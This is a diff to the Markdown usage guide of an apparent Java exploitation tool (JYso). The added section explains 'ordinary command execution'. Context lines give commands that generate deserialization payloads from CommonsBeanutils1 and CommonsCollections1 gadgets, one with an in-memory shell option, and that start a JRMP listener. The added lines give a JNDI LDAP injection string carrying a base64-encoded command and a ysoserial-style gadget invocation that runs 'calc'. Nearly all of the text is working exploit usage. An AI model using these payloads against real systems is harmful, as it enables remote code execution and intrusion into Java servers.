@@ -626,3 +626,15 @@ java -jar JYso-[version].jar -y -g CommonsBeanutils1 -p 'EX-MS-TEXMSFromThread' 
 ```
 java -cp JYso-[version].jar -y com.qi4l.jndi.exploit.JRMPListener 8888 -g CommonsCollections1 -p whoami
 ```
+
+## 2.3 普通命令执行
+
++ JNDI-Injection-Exploit 用法：
+```
+jndi:ldap://127.0.0.1:1389/[Basic or TomcatBypass ]/command/base64/[base64cmd]
+```
+
++ ysoserial
+```
+-y -g [Gadget] -p "calc" 
+```
